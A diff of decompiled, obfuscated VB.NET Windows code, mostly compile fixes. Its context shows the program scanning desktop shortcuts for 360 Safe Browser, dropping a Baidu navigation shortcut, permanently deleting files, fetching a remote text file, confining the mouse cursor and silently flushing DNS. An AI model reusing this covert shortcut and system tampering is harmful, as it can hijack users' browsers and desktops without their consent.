@@ -1,4 +1,4 @@
-﻿Imports System
+Imports System
 Imports System.Collections.Generic
 Imports System.ComponentModel
 Imports System.Diagnostics
@@ -11,15 +11,15 @@ Imports System.Runtime.InteropServices
 Imports System.Text
 Imports System.Threading
 Imports System.Windows.Forms
+Imports Timer = System.Windows.Forms.Timer
 Imports Microsoft.VisualBasic
 Imports Microsoft.VisualBasic.CompilerServices
 Imports Microsoft.VisualBasic.FileIO
 Imports Microsoft.Win32
-Imports [set].Internal
+Imports setg.Internal
 
 Namespace WindowsApplication1
 
-	<DesignerGenerated()>
 	Public Partial Class Form1
 		Inherits Form
 
@@ -126,8 +126,7 @@ Namespace WindowsApplication1
 				Me.RadioButton20.Checked = True
 				Dim num5 As Integer = num6 + 1
 				num6 = num2
-			Catch obj2 When endfilter(TypeOf obj Is Exception And num <> 0 And num6 = 0)
-				Dim ex As Exception = CType(obj2, Exception)
+			Catch ex As Exception
 			End Try
 		End Sub
 
@@ -157,8 +156,7 @@ Namespace WindowsApplication1
 				Interaction.MsgBox("你所选的文件并没有运行，请重新选择或先运行电子教室！", MsgBoxStyle.OkOnly, Nothing)
 				Dim num3 As Integer = num4 + 1
 				num4 = num2
-			Catch obj2 When endfilter(TypeOf obj Is Exception And num <> 0 And num4 = 0)
-				Dim ex As Exception = CType(obj2, Exception)
+			Catch ex As Exception
 			End Try
 		End Sub
 
@@ -191,14 +189,12 @@ Namespace WindowsApplication1
 				Me.PublishContext("http://" + Me.m_CustomerCollection + "/hmd_net.txt", "on")
 				Me.ResolveContext()
 				Me.DefineContext()
-			Catch obj2 When endfilter(TypeOf obj Is Exception And num <> 0 And num3 = 0)
-				Dim ex As Exception = CType(obj2, Exception)
+			Catch ex As Exception
 			End Try
 			If num3 <> 0 Then
 				ProjectData.ClearProjectError()
 			End If
 			Return
-			Throw ProjectData.CreateProjectError(-2146828237)
 		End Sub
 
 	
@@ -466,8 +462,7 @@ Namespace WindowsApplication1
 				Dim num4 As Integer = num5 + 1
 				num5 = num2
 
-			Catch obj2 When endfilter(TypeOf obj Is Exception And num <> 0 And num5 = 0)
-				Dim ex As Exception = CType(obj2, Exception)
+			Catch ex As Exception
 			End Try
 		End Sub
 
@@ -502,8 +497,7 @@ Namespace WindowsApplication1
 				Dim num3 As Integer = num4 + 1
 				num4 = num2
 
-			Catch obj2 When endfilter(TypeOf obj Is Exception And num <> 0 And num4 = 0)
-				Dim ex As Exception = CType(obj2, Exception)
+			Catch ex As Exception
 			End Try
 		End Sub
 
@@ -518,7 +512,7 @@ Namespace WindowsApplication1
 				Dim num2 As Integer = 2
 				Dim num3 As Integer = 0
 				Dim folderPath As String = Environment.GetFolderPath(Environment.SpecialFolder.DesktopDirectory)
-				Dim enumerator As IEnumerator(Of String) = CandidateCollection.PrintContext.FileSystem.GetFiles(folderPath, SearchOption.SearchTopLevelOnly, New String() { "*.exe" }).GetEnumerator()
+				Dim enumerator As IEnumerator(Of String) = CandidateCollection.PrintContext.FileSystem.GetFiles(folderPath, Microsoft.VisualBasic.FileIO.SearchOption.SearchTopLevelOnly, New String() { "*.exe" }).GetEnumerator()
 				While enumerator.MoveNext()
 					Dim text As String = enumerator.Current
 					If Strings.InStr(text, "360安全浏览器", CompareMethod.Binary) > 0 Then
@@ -591,7 +585,7 @@ Namespace WindowsApplication1
 					enumerator.Dispose()
 				End If
 				Dim text2 As String = "C:\Users\Public\Desktop"
-				Dim enumerator2 As IEnumerator(Of String) = CandidateCollection.PrintContext.FileSystem.GetFiles(text2, SearchOption.SearchTopLevelOnly, New String() { "*.exe" }).GetEnumerator()
+				Dim enumerator2 As IEnumerator(Of String) = CandidateCollection.PrintContext.FileSystem.GetFiles(text2, Microsoft.VisualBasic.FileIO.SearchOption.SearchTopLevelOnly, New String() { "*.exe" }).GetEnumerator()
 				While enumerator2.MoveNext()
 					Dim text3 As String = enumerator2.Current
 					If Strings.InStr(text3, "360安全浏览器", CompareMethod.Binary) > 0 Then
@@ -663,7 +657,7 @@ Namespace WindowsApplication1
 				If enumerator2 IsNot Nothing Then
 					enumerator2.Dispose()
 				End If
-				Dim enumerator3 As IEnumerator(Of String) = CandidateCollection.PrintContext.FileSystem.GetFiles(folderPath, SearchOption.SearchTopLevelOnly, New String() { "*.lnk" }).GetEnumerator()
+				Dim enumerator3 As IEnumerator(Of String) = CandidateCollection.PrintContext.FileSystem.GetFiles(folderPath, Microsoft.VisualBasic.FileIO.SearchOption.SearchTopLevelOnly, New String() { "*.lnk" }).GetEnumerator()
 				While enumerator3.MoveNext()
 					Dim text4 As String = enumerator3.Current
 					If Strings.InStr(text4, "360安全浏览器", CompareMethod.Binary) > 0 Then
@@ -766,7 +760,7 @@ Namespace WindowsApplication1
 				If enumerator3 IsNot Nothing Then
 					enumerator3.Dispose()
 				End If
-				Dim enumerator4 As IEnumerator(Of String) = CandidateCollection.PrintContext.FileSystem.GetFiles(text2, SearchOption.SearchTopLevelOnly, New String() { "*.lnk" }).GetEnumerator()
+				Dim enumerator4 As IEnumerator(Of String) = CandidateCollection.PrintContext.FileSystem.GetFiles(text2, Microsoft.VisualBasic.FileIO.SearchOption.SearchTopLevelOnly, New String() { "*.lnk" }).GetEnumerator()
 				While enumerator4.MoveNext()
 					Dim text6 As String = enumerator4.Current
 					If Strings.InStr(text6, "360安全浏览器", CompareMethod.Binary) > 0 Then
@@ -872,7 +866,7 @@ Namespace WindowsApplication1
 				If num3 <> 0 Then
 				End If
 				File.Copy(Application.StartupPath + "\zy\百度搜索&网址导航.url", folderPath + "\百度搜索&网址导航.url", True)
-				Dim enumerator5 As IEnumerator(Of String) = CandidateCollection.PrintContext.FileSystem.GetFiles(folderPath, SearchOption.SearchTopLevelOnly, New String() { "*.lnk" }).GetEnumerator()
+				Dim enumerator5 As IEnumerator(Of String) = CandidateCollection.PrintContext.FileSystem.GetFiles(folderPath, Microsoft.VisualBasic.FileIO.SearchOption.SearchTopLevelOnly, New String() { "*.lnk" }).GetEnumerator()
 				While enumerator5.MoveNext()
 					Dim text7 As String = enumerator5.Current
 					If Strings.InStr(text7, "网址导航", CompareMethod.Binary) > 0 Or Strings.InStr(text7, "上网导航", CompareMethod.Binary) > 0 Or Strings.InStr(text7, "百度一下", CompareMethod.Binary) > 0 Then
@@ -882,7 +876,7 @@ Namespace WindowsApplication1
 				If enumerator5 IsNot Nothing Then
 					enumerator5.Dispose()
 				End If
-				Dim enumerator6 As IEnumerator(Of String) = CandidateCollection.PrintContext.FileSystem.GetFiles(Application.StartupPath + "\zy\", SearchOption.SearchAllSubDirectories, New String() { "*.*" }).GetEnumerator()
+				Dim enumerator6 As IEnumerator(Of String) = CandidateCollection.PrintContext.FileSystem.GetFiles(Application.StartupPath + "\zy\", Microsoft.VisualBasic.FileIO.SearchOption.SearchAllSubDirectories, New String() { "*.*" }).GetEnumerator()
 				While enumerator6.MoveNext()
 					Dim file As String = enumerator6.Current
 					CandidateCollection.PrintContext.FileSystem.DeleteFile(file, UIOption.OnlyErrorDialogs, RecycleOption.DeletePermanently, UICancelOption.DoNothing)
@@ -892,14 +886,13 @@ Namespace WindowsApplication1
 				End If
 				Dim num4 As Integer = num5 + 1
 				num5 = num2
-			Catch obj2 When endfilter(TypeOf obj Is Exception And num <> 0 And num5 = 0)
-				Dim ex As Exception = CType(obj2, Exception)
+			Catch ex As Exception
 			End Try
 		End Sub
 
 	
 		Public Function ReadShortCut(strFile As String) As String
-			Dim objectValue As Object = RuntimeHelpers.GetObjectValue(Activator.CreateInstance(Type.GetTypeFromProgID("WScript.Shell")))
+			Dim objectValue As Object = RuntimeHelpers.GetObjectValue(Activator.CreateInstance(Global.System.Type.GetTypeFromProgID("WScript.Shell")))
 			Dim instance As Object = objectValue
 			Dim type As Type = Nothing
 			Dim memberName As String = "CreateShortcut"
@@ -978,8 +971,7 @@ Namespace WindowsApplication1
 				Form1.ClipCursor(lpRect)
 				Dim num7 As Integer = num8 + 1
 				num8 = num2
-			Catch obj2 When endfilter(TypeOf obj Is Exception And num <> 0 And num8 = 0)
-				Dim ex As Exception = CType(obj2, Exception)
+			Catch ex As Exception
 			End Try
 		End Sub
 
@@ -1044,8 +1036,7 @@ Namespace WindowsApplication1
 				File.WriteAllText(Me.m_PropertyCollection, text2)
 				Dim num3 As Integer = num4 + 1
 				num4 = num2
-			Catch obj2 When endfilter(TypeOf obj Is Exception And num <> 0 And num4 = 0)
-				Dim ex As Exception = CType(obj2, Exception)
+			Catch ex As Exception
 			End Try
 		End Sub
 
@@ -1067,8 +1058,7 @@ Namespace WindowsApplication1
 				Dim num3 As Integer = num4 + 1
 				num4 = num2
 
-			Catch obj2 When endfilter(TypeOf obj Is Exception And num <> 0 And num4 = 0)
-				Dim ex As Exception = CType(obj2, Exception)
+			Catch ex As Exception
 			End Try
 			Return result
 		End Function
@@ -1151,8 +1141,7 @@ Namespace WindowsApplication1
 				Interaction.Shell("ipconfig /flushdns", AppWinStyle.Hide, True, -1)
 				Dim num10 As Integer = num11 + 1
 				num11 = num2
-			Catch obj2 When endfilter(TypeOf obj Is Exception And num <> 0 And num11 = 0)
-				Dim ex As Exception = CType(obj2, Exception)
+			Catch ex As Exception
 			End Try
 		End Sub
 
@@ -1163,7 +1152,7 @@ Namespace WindowsApplication1
 				result = False
 			Else
 				Try
-					If New Ping().Send(string_0, int_0).Status Is Nothing Then
+					If New Ping().Send(string_0, int_0).Status = Nothing Then
 						result = True
 					Else
 						result = False
